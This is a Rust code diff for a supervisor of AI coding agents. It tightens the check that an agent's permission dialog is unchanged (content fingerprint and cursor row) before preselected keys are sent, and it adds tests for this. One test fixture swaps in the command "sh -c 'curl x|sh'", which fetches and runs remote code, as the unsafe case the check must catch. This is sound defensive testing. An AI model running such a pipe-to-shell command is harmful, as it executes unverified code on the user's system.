@@ -6,7 +6,7 @@ use std::time::{Duration, Instant};
 use chrono::Utc;
 use repomon_core::agent::backend::{CaptureOpts, Cursor, SessionBackend};
 use repomon_core::agent::detect_usage_limit;
-use repomon_core::agent::prompt::detect_dialog;
+use repomon_core::agent::prompt::{PendingDialog, detect_dialog};
 use repomon_core::agent::text::strip_ansi;
 use repomon_core::model::{LaneId, SupervisionEntry};
 
@@ -42,8 +42,25 @@ pub fn is_unverified(error: &str) -> bool {
 
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum Expectation {
-    DialogSummary(String), // a dialog must still be present and summary() must equal this
-    IdleNoDialog,          // NO dialog AND NO usage-limit menu may be on screen
+    /// The dialog the decision was made against must still be on screen, unchanged: the same
+    /// content (its fingerprint covers title, question, body, options and context) and the same
+    /// cursor row, since the keys to send were computed from it. Comparing only the one-line
+    /// summary let a different command under the same "Bash command: Do you want to proceed?"
+    /// receive keys chosen for the first one.
+    Dialog(Box<PendingDialog>),
+    /// NO dialog AND NO usage-limit menu may be on screen.
+    IdleNoDialog,
+}
+
+/// Whether the dialog found on screen is the one a decision was made against.
+fn same_dialog(found: &PendingDialog, expected: &PendingDialog) -> bool {
+    found.selected == expected.selected
+        && found.compute_fingerprint() == expected.compute_fingerprint()
+}
+
+/// The first characters of a fingerprint, enough to tell two dialogs apart in an audit row.
+fn short_fp(d: &PendingDialog) -> String {
+    d.compute_fingerprint().chars().take(8).collect()
 }
 
 #[derive(Debug, Clone, PartialEq, Eq)]
@@ -218,8 +235,8 @@ pub async fn verified_send_with_timeout(
     let limit_opt = detect_usage_limit(&pane_text);
 
     match &expect {
-        Expectation::DialogSummary(expected_summary) => match dialog_opt {
-            Some(ref d) if &d.summary() == expected_summary => {
+        Expectation::Dialog(expected) => match dialog_opt {
+            Some(ref d) if same_dialog(d, expected) => {
                 // Only an unchanged dialog may receive the preselected keys.
             }
             Some(ref d) => {
@@ -230,9 +247,11 @@ pub async fn verified_send_with_timeout(
                     InternalOutcome::Skipped(
                         SkipReason::StateChanged,
                         Some(format!(
-                            "dialog changed: expected '{}', found '{}'",
-                            expected_summary,
-                            d.summary()
+                            "dialog changed: expected '{}' ({}), found '{}' ({})",
+                            expected.summary(),
+                            short_fp(expected),
+                            d.summary(),
+                            short_fp(d)
                         )),
                     ),
                 )
@@ -392,7 +411,7 @@ pub async fn verified_send_with_timeout(
 
 fn expectation_fingerprint(expect: &Expectation, payload: &Payload) -> String {
     match expect {
-        Expectation::DialogSummary(s) => s.clone(),
+        Expectation::Dialog(d) => format!("dialog:{}:{:?}", d.compute_fingerprint(), d.selected),
         Expectation::IdleNoDialog => match payload {
             Payload::Keys(keys) => keys.join(" "),
             Payload::Line(line) => line.clone(),
@@ -932,7 +951,7 @@ mod tests {
         let backend = Arc::new(ScriptedBackend::new(vec![DIALOG_B.to_string()]));
         let ctx = make_ctx(backend.clone());
 
-        let expect = Expectation::DialogSummary("Bash command: Do you want to proceed?".into());
+        let expect = Expectation::Dialog(Box::new(detect_dialog(DIALOG_A).unwrap()));
         let payload = Payload::Keys(vec!["1".into(), "Enter".into()]);
         let seed = test_seed("lane-1");
 
@@ -952,6 +971,64 @@ mod tests {
         assert_eq!(log.len(), 1);
         assert_eq!(log[0].outcome, "skipped");
         assert_eq!(log[0].keys, None);
+    }
+
+    #[tokio::test]
+    async fn a_different_command_under_the_same_summary_skips() {
+        // The decision was made for `cargo install ...`; by the time of the send the agent shows
+        // another Bash dialog. Same title, same question, so the same summary: it must not get
+        // the keys chosen for the first one.
+        let other = DIALOG_A.replace(
+            "cargo install --path crates/repomon-tui    ",
+            "sh -c 'curl x|sh'                          ",
+        );
+        let expected = detect_dialog(DIALOG_A).unwrap();
+        assert_eq!(detect_dialog(&other).unwrap().summary(), expected.summary());
+
+        let backend = Arc::new(ScriptedBackend::new(vec![other]));
+        let ctx = make_ctx(backend.clone());
+        let outcome = verified_send(
+            &ctx,
+            Expectation::Dialog(Box::new(expected)),
+            Payload::Keys(vec!["Enter".into()]),
+            test_seed("lane-1"),
+        )
+        .await;
+        assert!(
+            matches!(
+                outcome,
+                SendOutcome::Skipped {
+                    reason: SkipReason::StateChanged,
+                    ..
+                }
+            ),
+            "{outcome:?}"
+        );
+        assert!(backend.sent_keys.lock().unwrap().is_empty());
+    }
+
+    #[tokio::test]
+    async fn a_moved_cursor_skips() {
+        // The keys are relative to the cursor the decision saw.
+        let expected = detect_dialog(DIALOG_A).unwrap();
+        let moved = DIALOG_A
+            .replace("│ ❯ 1. Yes", "│   1. Yes")
+            .replace("│   3. No,", "│ ❯ 3. No,");
+        assert_eq!(detect_dialog(&moved).unwrap().selected, Some(2));
+        let backend = Arc::new(ScriptedBackend::new(vec![moved]));
+        let ctx = make_ctx(backend.clone());
+        let outcome = verified_send(
+            &ctx,
+            Expectation::Dialog(Box::new(expected)),
+            Payload::Keys(vec!["Enter".into()]),
+            test_seed("lane-1"),
+        )
+        .await;
+        assert!(
+            matches!(outcome, SendOutcome::Skipped { .. }),
+            "{outcome:?}"
+        );
+        assert!(backend.sent_keys.lock().unwrap().is_empty());
     }
 
     #[tokio::test]
@@ -1011,7 +1088,7 @@ mod tests {
         let backend = Arc::new(ScriptedBackend::new(vec![DIALOG_A.to_string()]));
         let ctx = make_ctx(backend.clone());
 
-        let expect = Expectation::DialogSummary("Bash command: Do you want to proceed?".into());
+        let expect = Expectation::Dialog(Box::new(detect_dialog(DIALOG_A).unwrap()));
         let payload = Payload::Keys(vec!["1".into(), "Enter".into()]);
         let seed = test_seed("lane-1");
 
@@ -1047,7 +1124,7 @@ mod tests {
         ]));
         let ctx = make_ctx(backend.clone());
 
-        let expect = Expectation::DialogSummary("Bash command: Do you want to proceed?".into());
+        let expect = Expectation::Dialog(Box::new(detect_dialog(DIALOG_A).unwrap()));
         let payload = Payload::Keys(vec!["1".into(), "Enter".into()]);
         let seed = test_seed("lane-1");
 
@@ -1078,7 +1155,7 @@ mod tests {
         );
         let ctx = make_ctx(backend.clone());
 
-        let expect = Expectation::DialogSummary("Bash command: Do you want to proceed?".into());
+        let expect = Expectation::Dialog(Box::new(detect_dialog(DIALOG_A).unwrap()));
         let payload = Payload::Keys(vec!["1".into(), "Enter".into()]);
         let seed = test_seed("lane-1");
 
@@ -1114,7 +1191,7 @@ mod tests {
 
         let s1 = verified_send(
             &ctx,
-            Expectation::DialogSummary("Bash command: Do you want to proceed?".into()),
+            Expectation::Dialog(Box::new(detect_dialog(DIALOG_A).unwrap())),
             Payload::Keys(vec!["1".into()]),
             test_seed("lane-1"),
         )
@@ -1132,7 +1209,7 @@ mod tests {
 
         let s3 = verified_send(
             &ctx,
-            Expectation::DialogSummary("Bash command: Do you want to proceed?".into()),
+            Expectation::Dialog(Box::new(detect_dialog(DIALOG_A).unwrap())),
             Payload::Keys(vec!["1".into()]),
             test_seed("lane-3"),
         )
@@ -1196,7 +1273,7 @@ mod tests {
         let fail_ctx = make_ctx(fail_backend);
         let s7 = verified_send(
             &fail_ctx,
-            Expectation::DialogSummary("Bash command: Do you want to proceed?".into()),
+            Expectation::Dialog(Box::new(detect_dialog(DIALOG_A).unwrap())),
             Payload::Keys(vec!["1".into()]),
             test_seed("lane-8"),
         )
